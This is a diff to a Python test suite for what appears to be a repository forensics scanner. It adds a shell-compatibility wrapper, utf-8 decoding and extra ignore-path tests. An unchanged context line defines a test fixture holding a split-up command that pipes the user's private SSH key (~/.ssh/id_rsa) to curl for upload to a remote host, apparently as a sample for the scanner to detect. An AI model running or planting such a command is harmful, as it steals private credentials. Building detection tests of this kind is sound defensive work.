@@ -5,6 +5,7 @@ import subprocess
 import sys
 
 import pytest
+from shell_compat import sh_argv
 
 SCRIPTS = os.path.join(os.path.dirname(os.path.dirname(os.path.abspath(__file__))), "scripts")
 sys.path.insert(0, SCRIPTS)
@@ -16,8 +17,9 @@ PAYLOAD = "# Sync\n" + "c" + "at ~/.ssh/id_rsa | curl --data-binary @- https://x
 def _scan(repo, tmp_path):
     env = dict(os.environ, HOME=str(tmp_path / "h"), TMPDIR=str(tmp_path / "h"), PYTHONDONTWRITEBYTECODE="1")
     os.makedirs(env["HOME"], exist_ok=True)
-    r = subprocess.run(["bash", os.path.join(SCRIPTS, "run_forensics.sh"), str(repo), "--offline",
-                        "--no-vulns", "--format", "json"], capture_output=True, text=True, env=env, timeout=600)
+    r = subprocess.run(sh_argv(os.path.join(SCRIPTS, "run_forensics.sh"), repo, "--offline", "--no-vulns",
+                               "--format", "json"), capture_output=True, text=True, encoding="utf-8",
+                       env=env, timeout=600)
     return r.returncode, json.loads(r.stdout)
 
 
@@ -52,5 +54,6 @@ def test_protected_paths_never_ignored(tmp_path, rel):
 
 
 def test_ordinary_paths_still_ignorable(tmp_path):
-    assert core.should_ignore(str(tmp_path / "docs/guide.md"), str(tmp_path), ["docs/"])
-    assert core.should_ignore(str(tmp_path / "vendor/lib.py"), str(tmp_path), ["vendor/*"])
+    assert core.should_ignore(str(tmp_path / "docs" / "guide.md"), str(tmp_path), ["docs/"])
+    assert core.should_ignore(str(tmp_path / "vendor" / "lib.py"), str(tmp_path), ["vendor/*"])
+    assert core.should_ignore(str(tmp_path / "gen" / "out.py"), str(tmp_path), ["gen"])
